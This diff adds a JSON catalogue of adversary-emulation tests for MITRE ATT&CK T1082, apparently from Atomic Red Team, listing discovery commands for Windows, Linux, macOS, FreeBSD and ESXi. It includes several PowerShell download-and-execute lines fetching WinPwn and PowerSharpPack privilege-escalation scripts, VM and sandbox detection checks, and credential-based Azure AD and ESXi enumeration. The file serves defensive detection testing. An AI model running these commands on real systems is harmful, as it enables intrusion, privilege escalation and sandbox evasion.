@@ -1,0 +1,247 @@
+{
+  "ID": "T1082",
+  "Title": "System Information Discovery",
+  "Description": "This technique covers methods adversaries use to gather detailed information about an operating system and underlying hardware, including OS version, hostname, BIOS, hardware/virtualization indicators, locale, drives, and other configuration details to inform follow-on actions.",
+  "atomic_tests": [
+    {
+      "title": "System Information Discovery",
+      "auto_generated_guid": "66703791-c902-4560-8770-42b8a91f7667",
+      "description": "Displays Windows system information and queries the registry for disk enumeration details.",
+      "command": "systeminfo\nreg query HKLM\\SYSTEM\\CurrentControlSet\\Services\\Disk\\Enum\n"
+    },
+    {
+      "title": "System Information Discovery",
+      "auto_generated_guid": "edff98ec-0f73-4f63-9890-6b117092aff6",
+      "description": "Displays macOS system profiler information and lists installed applications.",
+      "command": "system_profiler\nls -al /Applications\n"
+    },
+    {
+      "title": "List OS Information",
+      "auto_generated_guid": "cccb070c-df86-4216-a5bc-9fb60c74e27c",
+      "description": "Collects kernel and OS release information along with uptime into an output file and displays it.",
+      "command": "uname -a >> #{output_file}\nif [ -f /etc/lsb-release ]; then cat /etc/lsb-release >> #{output_file}; fi\nif [ -f /etc/redhat-release ]; then cat /etc/redhat-release >> #{output_file}; fi   \nif [ -f /etc/issue ]; then cat /etc/issue >> #{output_file}; fi\nif [ -f /etc/os-release ]; then cat /etc/os-release >> #{output_file}; fi\nuptime >> #{output_file}\ncat #{output_file} 2>/dev/null\n"
+    },
+    {
+      "title": "Linux VM Check via Hardware",
+      "auto_generated_guid": "31dad7ad-2286-4c02-ae92-274418c85fec",
+      "description": "Inspects hardware-related system files and tools to detect indicators of running in a virtualized environment.",
+      "command": "if [ -f /sys/class/dmi/id/bios_version ]; then cat /sys/class/dmi/id/bios_version | grep -i amazon; fi\nif [ -f /sys/class/dmi/id/product_name ]; then cat /sys/class/dmi/id/product_name | grep -i \"Droplet\\|HVM\\|VirtualBox\\|VMware\"; fi\nif [ -f /sys/class/dmi/id/chassis_vendor ]; then cat /sys/class/dmi/id/chassis_vendor | grep -i \"Xen\\|Bochs\\|QEMU\"; fi\nif [ -x \"$(command -v dmidecode)\" ]; then sudo dmidecode | grep -i \"microsoft\\|vmware\\|virtualbox\\|quemu\\|domu\"; fi\nif [ -f /proc/scsi/scsi ]; then cat /proc/scsi/scsi | grep -i \"vmware\\|vbox\"; fi\nif [ -f /proc/ide/hd0/model ]; then cat /proc/ide/hd0/model | grep -i \"vmware\\|vbox\\|qemu\\|virtual\"; fi\nif [ -x \"$(command -v lspci)\" ]; then sudo lspci | grep -i \"vmware\\|virtualbox\"; fi\nif [ -x \"$(command -v lscpu)\" ]; then sudo lscpu | grep -i \"Xen\\|KVM\\|Microsoft\"; fi\n"
+    },
+    {
+      "title": "Linux VM Check via Kernel Modules",
+      "auto_generated_guid": "8057d484-0fae-49a4-8302-4812c4f1e64e",
+      "description": "Greps loaded kernel modules for known virtualization guest module names to detect VM presence.",
+      "command": "sudo lsmod | grep -i \"vboxsf\\|vboxguest\"\nsudo lsmod | grep -i \"vmw_baloon\\|vmxnet\"\nsudo lsmod | grep -i \"xen-vbd\\|xen-vnif\"\nsudo lsmod | grep -i \"virtio_pci\\|virtio_net\"\nsudo lsmod | grep -i \"hv_vmbus\\|hv_blkvsc\\|hv_netvsc\\|hv_utils\\|hv_storvsc\"\n"
+    },
+    {
+      "title": "FreeBSD VM Check via Kernel Modules",
+      "auto_generated_guid": "eefe6a49-d88b-41d8-8fc2-b46822da90d3",
+      "description": "Greps loaded kernel modules for virtualization-related module names on FreeBSD.",
+      "command": "kldstat | grep -i \"vmm\"\nkldstat | grep -i \"vbox\"\n"
+    },
+    {
+      "title": "Hostname Discovery (Windows)",
+      "auto_generated_guid": "85cfbf23-4a1e-4342-8792-007e004b975f",
+      "description": "Displays the Windows hostname using the hostname command.",
+      "command": "hostname\n"
+    },
+    {
+      "title": "Hostname Discovery",
+      "auto_generated_guid": "486e88ea-4f56-470f-9b57-3f4d73f39133",
+      "description": "Displays the system hostname on FreeBSD, Linux, or macOS.",
+      "command": "hostname\n"
+    },
+    {
+      "title": "Windows MachineGUID Discovery",
+      "auto_generated_guid": "224b4daf-db44-404e-b6b2-f4d1f0126ef8",
+      "description": "Queries the registry to retrieve the Windows MachineGuid value.",
+      "command": "REG QUERY HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Cryptography /v MachineGuid\n"
+    },
+    {
+      "title": "Griffon Recon",
+      "auto_generated_guid": "69bd4abe-8759-49a6-8d21-0f15822d6370",
+      "description": "Runs a VBScript that emulates the Griffon malware's reconnaissance routine and prints results to the screen.",
+      "command": "cscript \"#{vbscript}\"\n"
+    },
+    {
+      "title": "Environment variables discovery on windows",
+      "auto_generated_guid": "f400d1c0-1804-4ff8-b069-ef5ddd2adbf3",
+      "description": "Lists all environment variables and path information on Windows.",
+      "command": "set\n"
+    },
+    {
+      "title": "Environment variables discovery on freebsd, macos and linux",
+      "auto_generated_guid": "fcbdd43f-f4ad-42d5-98f3-0218097e2720",
+      "description": "Lists all environment variables on FreeBSD, macOS, or Linux.",
+      "command": "env\n"
+    },
+    {
+      "title": "Show System Integrity Protection status (MacOS)",
+      "auto_generated_guid": "327cc050-9e99-4c8e-99b5-1d15f2fb6b96",
+      "description": "Reads and displays the System Integrity Protection status using csrutil.",
+      "command": "csrutil status\n"
+    },
+    {
+      "title": "WinPwn - winPEAS",
+      "auto_generated_guid": "eea1d918-825e-47dd-acc2-814d6c58c0e1",
+      "description": "Downloads WinPwn and invokes its winPEAS function to discover local privilege escalation vectors.",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nwinPEAS -noninteractive -consoleoutput"
+    },
+    {
+      "title": "WinPwn - itm4nprivesc",
+      "auto_generated_guid": "3d256a2f-5e57-4003-8eb6-64d91b1da7ce",
+      "description": "Downloads WinPwn and invokes its itm4nprivesc function to discover local privilege escalation vectors.",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nitm4nprivesc -noninteractive -consoleoutput"
+    },
+    {
+      "title": "WinPwn - Powersploits privesc checks",
+      "auto_generated_guid": "345cb8e4-d2de-4011-a580-619cf5a9e2d7",
+      "description": "Downloads WinPwn and invokes its oldchecks function to run PowerSploit-based privilege escalation checks.",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\noldchecks -noninteractive -consoleoutput"
+    },
+    {
+      "title": "WinPwn - General privesc checks",
+      "auto_generated_guid": "5b6f39a2-6ec7-4783-a5fd-2c54a55409ed",
+      "description": "Downloads WinPwn and invokes its otherchecks function to run general privilege escalation checks.",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\notherchecks -noninteractive -consoleoutput"
+    },
+    {
+      "title": "WinPwn - GeneralRecon",
+      "auto_generated_guid": "7804659b-fdbf-4cf6-b06a-c03e758590e8",
+      "description": "Downloads WinPwn and invokes its Generalrecon function to collect general system information.",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nGeneralrecon -consoleoutput -noninteractive"
+    },
+    {
+      "title": "WinPwn - Morerecon",
+      "auto_generated_guid": "3278b2f6-f733-4875-9ef4-bfed34244f0a",
+      "description": "Downloads WinPwn and invokes its Morerecon function to gather additional local system information.",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nMorerecon -noninteractive -consoleoutput"
+    },
+    {
+      "title": "WinPwn - RBCD-Check",
+      "auto_generated_guid": "dec6a0d8-bcaf-4c22-9d48-2aee59fb692b",
+      "description": "Downloads WinPwn and invokes its RBCD-Check function to search for Resource-Based Constrained Delegation attack paths.",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nRBCD-Check -consoleoutput -noninteractive"
+    },
+    {
+      "title": "WinPwn - PowerSharpPack - Watson searching for missing windows patches",
+      "auto_generated_guid": "07b18a66-6304-47d2-bad0-ef421eb2e107",
+      "description": "Downloads the PowerSharpPack Watson script and invokes it to search for missing Windows patches.",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpWatson.ps1')\nInvoke-watson"
+    },
+    {
+      "title": "WinPwn - PowerSharpPack - Sharpup checking common Privesc vectors",
+      "auto_generated_guid": "efb79454-1101-4224-a4d0-30c9c8b29ffc",
+      "description": "Downloads the PowerSharpPack SharpUp script and invokes it to audit common privilege escalation vectors.",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpUp.ps1')\nInvoke-SharpUp -command \"audit\""
+    },
+    {
+      "title": "WinPwn - PowerSharpPack - Seatbelt",
+      "auto_generated_guid": "5c16ceb4-ba3a-43d7-b848-a13c1f216d95",
+      "description": "Downloads the PowerSharpPack Seatbelt script and runs it to perform host security survey checks.",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Seatbelt.ps1')\nInvoke-Seatbelt -Command \"-group=all\""
+    },
+    {
+      "title": "Azure Security Scan with SkyArk",
+      "auto_generated_guid": "26a18d3d-f8bc-486b-9a33-d6df5d78a594",
+      "description": "Uses the SkyArk AzureStealth module to authenticate to Azure AD and scan for admin and regular users in a tenant.",
+      "command": "Import-Module \"PathToAtomicsFolder\\..\\ExternalPayloads\\AzureStealth.ps1\" -force      \n$Password = ConvertTo-SecureString -String \"#{password}\" -AsPlainText -Force\n$Credential = New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList \"#{username}\", $Password\nConnect-AzAccount -Credential $Credential\nConnect-AzureAD -Credential $Credential\nScan-AzureAdmins -UseCurrentCred\n"
+    },
+    {
+      "title": "Linux List Kernel Modules",
+      "auto_generated_guid": "034fe21c-3186-49dd-8d5d-128b35f181c7",
+      "description": "Enumerates loaded kernel modules using lsmod and kmod, then filters for VMware-related modules.",
+      "command": "lsmod\nkmod list\ngrep vmw /proc/modules\n"
+    },
+    {
+      "title": "FreeBSD List Kernel Modules",
+      "auto_generated_guid": "4947897f-643a-4b75-b3f5-bed6885749f6",
+      "description": "Enumerates loaded kernel modules using kldstat and filters for VMM-related modules.",
+      "command": "kldstat\nkldstat | grep vmm\n"
+    },
+    {
+      "title": "System Information Discovery with WMIC",
+      "auto_generated_guid": "8851b73a-3624-4bf7-8704-aa312411565c",
+      "description": "Uses WMIC commands to gather CPU, memory, baseboard, BIOS, GPU, OS, and disk drive information.",
+      "command": "wmic cpu get name\nwmic MEMPHYSICAL get MaxCapacity\nwmic baseboard get product\nwmic baseboard get version\nwmic bios get SMBIOSBIOSVersion\nwmic path win32_VideoController get name\nwmic path win32_VideoController get DriverVersion\nwmic path win32_VideoController get VideoModeDescription\nwmic OS get Caption,OSArchitecture,Version\nwmic DISKDRIVE get Caption\nGet-WmiObject win32_bios\n"
+    },
+    {
+      "title": "System Information Discovery",
+      "auto_generated_guid": "4060ee98-01ae-4c8e-8aad-af8300519cc7",
+      "description": "Runs the gatherNetworkInfo.vbs script to collect OS, DNS, and firewall configuration details.",
+      "command": "wscript.exe C:\\Windows\\System32\\gatherNetworkInfo.vbs\n"
+    },
+    {
+      "title": "Check computer location",
+      "auto_generated_guid": "96be6002-9200-47db-94cb-c3e27de1cb36",
+      "description": "Queries the registry for the configured country/geo code, often used for geofencing checks.",
+      "command": "reg query \"HKEY_CURRENT_USER\\Control Panel\\International\\Geo\"\n"
+    },
+    {
+      "title": "BIOS Information Discovery through Registry ",
+      "auto_generated_guid": "f2f91612-d904-49d7-87c2-6c165d23bead",
+      "description": "Queries the registry for BIOS and video BIOS version information, often used for sandbox detection.",
+      "command": "reg query HKEY_LOCAL_MACHINE\\HARDWARE\\DESCRIPTION\\System /v SystemBiosVersion\nreg query HKEY_LOCAL_MACHINE\\HARDWARE\\DESCRIPTION\\System /v VideoBiosVersion\n"
+    },
+    {
+      "title": "ESXi - VM Discovery using ESXCLI",
+      "auto_generated_guid": "2040405c-eea6-4c1c-aef3-c2acc430fac9",
+      "description": "Uses plink to SSH into an ESXi host and run ESXCLI commands to enumerate virtual machines.",
+      "command": " echo \"\" | \"#{plink_file}\" \"#{vm_host}\" -ssh  -l \"#{vm_user}\" -pw \"#{vm_pass}\" -m \"#{cli_script}\"\n"
+    },
+    {
+      "title": "ESXi - Darkside system information discovery",
+      "auto_generated_guid": "f89812e5-67d1-4f49-86fa-cbc6609ea86a",
+      "description": "Uses plink to SSH into an ESXi host and run ESXCLI commands emulating Darkside ransomware's system discovery.",
+      "command": " echo \"\" | \"#{plink_file}\" \"#{vm_host}\" -ssh  -l \"#{vm_user}\" -pw \"#{vm_pass}\" -m \"#{cli_script}\"\n"
+    },
+    {
+      "title": "sysctl to gather macOS hardware info",
+      "auto_generated_guid": "c8d40da9-31bd-47da-a497-11ea55d1ef6c",
+      "description": "Uses sysctl to retrieve the macOS hardware model, useful for detecting physical vs virtual hosts.",
+      "command": "sysctl -n hw.model"
+    },
+    {
+      "title": "operating system discovery ",
+      "auto_generated_guid": "70e13ef4-5a74-47e4-9d16-760b41b0e2db",
+      "description": "Uses Get-CimInstance to retrieve operating system caption, version, and architecture details.",
+      "command": "Get-CimInstance Win32_OperatingSystem | Select-Object Caption, Version, ServicePackMajorVersion, OSArchitecture, CSName, WindowsDirectory | Out-null"
+    },
+    {
+      "title": "Check OS version via \"ver\" command",
+      "auto_generated_guid": "f6ecb109-df24-4303-8d85-1987dbae6160",
+      "description": "Displays the Windows OS version using the ver command.",
+      "command": "ver"
+    },
+    {
+      "title": "Display volume shadow copies with \"vssadmin\"",
+      "auto_generated_guid": "7161b085-816a-491f-bab4-d68e974b7995",
+      "description": "Lists all available volume shadow copies along with creation time and location using vssadmin.",
+      "command": "vssadmin.exe list shadows"
+    },
+    {
+      "title": "Identify System Locale and Regional Settings with PowerShell",
+      "auto_generated_guid": "ce479c1a-e8fa-42b2-812a-96b0f2f4d28a",
+      "description": "Uses PowerShell's Get-Culture to gather system locale and regional settings and writes them to a temp file.",
+      "command": "powershell.exe -c \"Get-Culture | Format-List | Out-File -FilePath %TMP%\\a.txt\"\n"
+    },
+    {
+      "title": "Enumerate Available Drives via gdr",
+      "auto_generated_guid": "c187c9bc-4511-40b3-aa10-487b2c70b6a5",
+      "description": "Uses PowerShell's gdr cmdlet to list available file system drives.",
+      "command": "powershell.exe -c \"gdr -PSProvider 'FileSystem'\"\n"
+    },
+    {
+      "title": "Discover OS Product Name via Registry",
+      "auto_generated_guid": "be3b5fe3-a575-4fb8-83f6-ad4a68dd5ce7",
+      "description": "Queries the registry via reg.exe to display the operating system's product name.",
+      "command": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v ProductName\n"
+    },
+    {
+      "title": "Discover OS Build Number via Registry",
+      "auto_generated_guid": "acfcd709-0013-4f1e-b9ee-bc1e7bafaaec",
+      "description": "Queries the registry via reg.exe to display the operating system's current build number.",
+      "command": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v CurrentBuildNumber\n"
+    }
+  ]
+}
